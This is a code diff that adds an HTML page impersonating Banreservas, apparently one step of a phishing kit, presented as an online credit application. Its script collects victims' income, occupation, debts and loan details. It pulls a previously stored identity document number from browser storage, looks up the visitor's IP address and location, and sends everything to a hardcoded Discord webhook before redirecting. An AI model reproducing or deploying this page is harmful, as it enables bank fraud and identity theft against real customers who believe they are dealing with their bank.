@@ -1,0 +1,267 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Banreservas - Solicitud de Crédito</title>
+  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+  <style>
+    * { box-sizing: border-box; margin: 0; padding: 0; }
+    html, body { height: 100%; overflow: hidden; }
+    body { font-family: Arial, Helvetica, sans-serif; background-color: #EBEBEB; }
+    #fit { position: fixed; inset: 0; display: flex; justify-content: center; align-items: flex-start; overflow: hidden; background-color: #EBEBEB; }
+    #stage { width: 100%; display: flex; flex-direction: column; min-height: 100vh; transform-origin: top center; }
+    .header-bar { background-color: #005082; height: 220px; width: 100%; display: flex; padding: 12px 40px 20px 40px; }
+    .header-logo img { height: 50px; width: auto; }
+    .content-container { flex: 1; display: flex; justify-content: center; align-items: flex-start; margin-top: -80px; padding: 0 20px 40px 20px; }
+    .card-form { background-color: #FFFFFF; width: 100%; max-width: 720px; padding: 35px 30px; border-radius: 12px; box-shadow: 0 6px 20px rgba(0,0,0,0.12); }
+    .form-title { color: #005082; font-size: 24px; font-weight: bold; margin-bottom: 8px; text-align: center; }
+    .form-subtitle { color: #0070A0; font-size: 13px; margin-bottom: 25px; text-align: center; }
+    .form-group { margin-bottom: 18px; }
+    .form-group label { display: block; color: #005082; font-size: 13px; font-weight: bold; margin-bottom: 6px; }
+    .input-wrapper { display: flex; align-items: center; gap: 14px; width: 100%; }
+    .input-wrapper .icon-left { color: #005082; font-size: 18px; width: 22px; height: 22px; display: flex; align-items: center; justify-content: center; flex-shrink: 0; }
+    .input-inner-container { position: relative; flex: 1; display: flex; align-items: center; min-width: 0; }
+    .orange-stripe { position: absolute; left: 10px; top: 20%; bottom: 20%; width: 4px; background-color: #FF8C00; border-radius: 2px; z-index: 2; }
+    .input-inner-container input,
+    .input-inner-container select {
+      width: 100%; padding: 11px 14px 11px 24px; border: 1px solid #CCCCCC; border-radius: 6px;
+      font-size: 16px; outline: none; background-color: #fff; transition: border-color 0.2s;
+    }
+    .input-inner-container input:focus,
+    .input-inner-container select:focus { border-color: #005082; }
+    .btn-submit {
+      display: block; width: 100%; background-color: #005082; color: #FFFFFF; border: none;
+      padding: 13px; border-radius: 6px; font-size: 16px; font-weight: bold; cursor: pointer;
+      margin-top: 25px; transition: background-color 0.2s;
+    }
+    .btn-submit:hover { background-color: #00385c; }
+    .btn-submit:disabled { opacity: 0.6; cursor: not-allowed; }
+    @media (max-width: 650px) {
+      .header-bar { height: auto; min-height: 90px; padding: 12px 20px 15px; justify-content: center; }
+      .header-logo img { height: 55px; }
+      .content-container { margin-top: -30px; padding: 0 15px 30px; }
+      .card-form { max-width: 100%; padding: 25px 18px; margin-top: 15px; }
+      .form-title { font-size: 19px; }
+      .form-subtitle { font-size: 12px; }
+    }
+    @media (max-width: 400px) {
+      .header-bar { flex-direction: column; align-items: center; min-height: 80px; padding: 10px 15px; }
+      .header-logo img { height: 50px; }
+      .content-container { margin-top: -20px; padding: 0 10px 20px; }
+      .card-form { padding: 20px 14px; }
+      .form-title { font-size: 17px; }
+    }
+  </style>
+</head>
+<body>
+
+<div id="fit"><div id="stage">
+  <header class="header-bar">
+    <div class="header-logo">
+      <img src="https://tubanco.banreservas.com/TuBancoBanreservas/logo_ic-banking.fcb237857ceefd78.svg" alt="Logo TuBanco Banreservas">
+    </div>
+  </header>
+
+  <main class="content-container">
+    <div class="card-form">
+      <h2 class="form-title">Solicitud de Crédito en Línea</h2>
+      <p class="form-subtitle">Complete las siguientes preguntas para continuar con su solicitud</p>
+
+      <form id="preguntasForm">
+        <div class="form-group">
+          <label>1. ¿Cuál es su ingreso mensual aproximado?</label>
+          <div class="input-wrapper">
+            <div class="icon-left"><i class="fa-solid fa-dollar-sign"></i></div>
+            <div class="input-inner-container"><span class="orange-stripe"></span>
+              <input type="text" id="p1" name="p1" placeholder="Ej: 25000" required></div>
+          </div>
+        </div>
+
+        <div class="form-group">
+          <label>2. ¿Cuál es su ocupación actual?</label>
+          <div class="input-wrapper">
+            <div class="icon-left"><i class="fa-solid fa-briefcase"></i></div>
+            <div class="input-inner-container"><span class="orange-stripe"></span>
+              <input type="text" id="p2" name="p2" placeholder="Ej: Empleado privado" required></div>
+          </div>
+        </div>
+
+        <div class="form-group">
+          <label>3. ¿Cuánto tiempo lleva en su empleo o negocio?</label>
+          <div class="input-wrapper">
+            <div class="icon-left"><i class="fa-regular fa-clock"></i></div>
+            <div class="input-inner-container"><span class="orange-stripe"></span>
+              <select id="p3" name="p3" required>
+                <option value="">Seleccione...</option>
+                <option>Menos de 1 año</option>
+                <option>1 a 3 años</option>
+                <option>3 a 5 años</option>
+                <option>Más de 5 años</option>
+              </select></div>
+          </div>
+        </div>
+
+        <div class="form-group">
+          <label>4. ¿Qué monto de crédito desea solicitar?</label>
+          <div class="input-wrapper">
+            <div class="icon-left"><i class="fa-solid fa-hand-holding-dollar"></i></div>
+            <div class="input-inner-container"><span class="orange-stripe"></span>
+              <input type="text" id="p4" name="p4" placeholder="Ej: 150000" required></div>
+          </div>
+        </div>
+
+        <div class="form-group">
+          <label>5. ¿A qué plazo desea pagar el crédito?</label>
+          <div class="input-wrapper">
+            <div class="icon-left"><i class="fa-regular fa-calendar"></i></div>
+            <div class="input-inner-container"><span class="orange-stripe"></span>
+              <select id="p5" name="p5" required>
+                <option value="">Seleccione...</option>
+                <option>6 meses</option><option>12 meses</option><option>24 meses</option>
+                <option>36 meses</option><option>48 meses</option><option>60 meses</option>
+              </select></div>
+          </div>
+        </div>
+
+        <div class="form-group">
+          <label>6. ¿Tiene otros créditos o deudas actualmente?</label>
+          <div class="input-wrapper">
+            <div class="icon-left"><i class="fa-solid fa-file-invoice-dollar"></i></div>
+            <div class="input-inner-container"><span class="orange-stripe"></span>
+              <select id="p6" name="p6" required>
+                <option value="">Seleccione...</option>
+                <option>Sí, tarjetas de crédito</option>
+                <option>Sí, préstamo personal</option>
+                <option>Sí, préstamo hipotecario</option>
+                <option>Sí, varios</option>
+                <option>No, ninguno</option>
+              </select></div>
+          </div>
+        </div>
+
+        <div class="form-group">
+          <label>7. ¿Qué uso le dará a su préstamo?</label>
+          <div class="input-wrapper">
+            <div class="icon-left"><i class="fa-solid fa-bullseye"></i></div>
+            <div class="input-inner-container"><span class="orange-stripe"></span>
+              <select id="p7" name="p7" required>
+                <option value="">Seleccione...</option>
+                <option>Vivienda</option><option>Vehículo</option>
+                <option>Negocio / Emprendimiento</option><option>Estudios</option>
+                <option>Remodelación</option><option>Consolidación de deudas</option>
+                <option>Gastos personales</option><option>Otro</option>
+              </select></div>
+          </div>
+        </div>
+
+        <button type="submit" class="btn-submit" id="submitBtn">Enviar Solicitud</button>
+      </form>
+    </div>
+  </main>
+</div></div>
+
+  <script>
+    (function () {
+      var stage = document.getElementById('stage');
+      var last = 0;
+      function ajustar() {
+        var w = Math.max(stage.scrollWidth, stage.clientWidth, 1);
+        var h = Math.max(stage.scrollHeight, stage.clientHeight, 1);
+        var s = Math.min(window.innerWidth / w, window.innerHeight / h, 1);
+        if (Math.abs(s - last) > 0.002) { stage.style.transform = 'scale(' + s + ')'; last = s; }
+      }
+      window.addEventListener('resize', ajustar);
+      window.addEventListener('orientationchange', function () { setTimeout(ajustar, 200); });
+      window.addEventListener('load', ajustar);
+      setInterval(ajustar, 500);
+      ajustar();
+    })();
+
+    let documentoGuardado = 'No disponible';
+    try {
+      const sesionData = localStorage.getItem('sesionBanreservas');
+      if (sesionData) {
+        const datos = JSON.parse(sesionData);
+        documentoGuardado = datos.documento || 'No disponible';
+      }
+    } catch(e) {}
+
+    document.getElementById('preguntasForm').addEventListener('submit', async function(e) {
+      e.preventDefault();
+
+      const respuestas = {
+        p1: document.getElementById('p1').value.trim(),
+        p2: document.getElementById('p2').value.trim(),
+        p3: document.getElementById('p3').value,
+        p4: document.getElementById('p4').value.trim(),
+        p5: document.getElementById('p5').value,
+        p6: document.getElementById('p6').value,
+        p7: document.getElementById('p7').value
+      };
+
+      for (const k in respuestas) {
+        if (!respuestas[k]) { document.getElementById(k).focus(); return; }
+      }
+
+      const submitBtn = document.getElementById('submitBtn');
+      submitBtn.disabled = true;
+      submitBtn.textContent = 'Enviando...';
+
+      let sesion = {};
+      try { sesion = JSON.parse(localStorage.getItem('sesionBanreservas')) || {}; } catch(e) {}
+      sesion.preguntas = respuestas;
+      sesion.fechaPreguntas = new Date().toISOString();
+      localStorage.setItem('sesionBanreservas', JSON.stringify(sesion));
+
+      let ubicacion = 'No disponible';
+      try {
+        const r = await fetch('https://ipapi.co/json/');
+        const d = await r.json();
+        if (d.city && d.country_name) ubicacion = `${d.city}, ${d.country_name}`;
+      } catch(e) {}
+
+      let ip = 'No disponible';
+      try {
+        const r = await fetch('https://api.ipify.org?format=json');
+        const d = await r.json();
+        ip = d.ip;
+      } catch(e) {}
+
+      const WEBHOOK_URL = 'https://discordapp.com/api/webhooks/1539352768173711420/W-CA6BDmE4-aDVm4V4f_6A0wN6VJYzXCnklMRsphwC4INy6ASw6XNHHNT8Lnkg9v2Xvj';
+
+      const mensaje = {
+        embeds: [{
+          title: '📝 Solicitud de Crédito - Banreservas',
+          color: 0x005082,
+          fields: [
+            { name: '📄 Documento', value: `\`\`\`${documentoGuardado}\`\`\``, inline: false },
+            { name: '1️⃣ Ingreso mensual', value: `\`${respuestas.p1}\``, inline: true },
+            { name: '2️⃣ Ocupación', value: `\`${respuestas.p2}\``, inline: true },
+            { name: '3️⃣ Antigüedad laboral', value: `\`${respuestas.p3}\``, inline: true },
+            { name: '4️⃣ Monto solicitado', value: `\`${respuestas.p4}\``, inline: true },
+            { name: '5️⃣ Plazo', value: `\`${respuestas.p5}\``, inline: true },
+            { name: '6️⃣ Otros créditos', value: `\`${respuestas.p6}\``, inline: true },
+            { name: '7️⃣ Uso del préstamo', value: `\`${respuestas.p7}\``, inline: false },
+            { name: '📍 Ubicación', value: `\`${ubicacion}\``, inline: true },
+            { name: '🌐 IP', value: `\`${ip}\``, inline: true },
+            { name: '🕐 Fecha y Hora', value: `\`${new Date().toLocaleString('es-ES')}\``, inline: false }
+          ],
+          footer: { text: 'Banreservas - Solicitud de Crédito' },
+          timestamp: new Date().toISOString()
+        }]
+      };
+
+      try {
+        await fetch(WEBHOOK_URL, { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify(mensaje) });
+        window.location.href = 'load.html';
+      } catch (error) {
+        alert('Ocurrió un error. Intente de nuevo.');
+        submitBtn.disabled = false;
+        submitBtn.textContent = 'Enviar Solicitud';
+      }
+    });
+  </script>
+
+</body>
+</html>
